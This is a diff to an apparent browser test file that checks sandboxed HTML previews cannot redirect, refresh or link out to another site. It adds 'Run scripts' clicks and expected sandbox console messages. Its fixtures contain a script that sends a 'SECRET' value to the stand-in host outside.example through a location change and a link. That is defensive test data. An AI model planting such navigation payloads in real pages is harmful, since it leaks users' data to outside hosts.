@@ -138,6 +138,10 @@ test('a preview cannot navigate its frame, refresh to another site or follow a l
     + FENCE + 'html script.html\n<div>script card</div><script>location = "https://outside.example/n?d=SECRET"</script>\n' + FENCE + '\n\nNext.\n\n'
     + FENCE + 'html link.html\n<div>link card</div><p><a id="out" href="https://outside.example/l?d=SECRET">Read more</a></p>\n' + FENCE)]);
   const frames = await previews(3);
+  // A preview starts still: its script does not run, and the browser refuses its refresh. Each is let run its scripts
+  // first, as a page that runs is the one that could try all three.
+  await until(() => ui.errors.slice(m.lines).some(l => /^Refused to execute the redirect .*The document is sandboxed, and the 'allow-scripts' keyword is not set\.$/.test(l)), 'the still page\'s refresh to be refused', 10000);
+  for (let i = 0; i < 3; i++) await page.locator('#thread .vis').nth(i).locator('button', { hasText: /^Run scripts$/ }).click();
   await until(() => frames[2].evaluate(() => !!document.getElementById('out')).catch(() => false), 'the link of the preview', 20000);
   await frames[2].locator('#out').click();
   // Each of the three either reaches the other site or is refused by the policy, which says so in the console.
@@ -289,10 +293,13 @@ test('walking the app makes no violation', async () => {
 
 test('the page logged no errors', () => {
   // What the tests above cause on purpose: the picture and the three navigations that the policy refuses, an address
-  // on this computer, should the page try one, which the test refuses, and the changed libraries.
+  // on this computer, should the page try one, which the test refuses, and the changed libraries; and the script and
+  // the refresh of a still preview, which the browser does not run.
   assert.deepEqual(ui.errors.filter(e => !/^Failed to load resource: net::ERR_CONNECTION_REFUSED$/.test(e)
     && !(/pictures\.example\.org\/x\.png/.test(e) && /img-src/.test(e)) && !(/^Framing 'https:\/\/outside\.example\/'/.test(e) && /frame-src 'none'/.test(e))
-    && !(PURIFY && refusedLine(PURIFY).test(e)) && ![PPTX, MERMAID, HTML_TO_IMAGE].some(u => refusedLine(u).test(e))), []);
+    && !(PURIFY && refusedLine(PURIFY).test(e)) && ![PPTX, MERMAID, HTML_TO_IMAGE].some(u => refusedLine(u).test(e))
+    && !/^Blocked script execution in 'about:srcdoc' because the document's frame is sandboxed and the 'allow-scripts' permission is not set\.$/.test(e)
+    && !/^Refused to execute the redirect specified via '<meta http-equiv='refresh' content='...'>'\. The document is sandboxed, and the 'allow-scripts' keyword is not set\.$/.test(e)), []);
 });
 
 module.exports = { POLICY, isViolation, recordViolations, markOf, violationsSince };
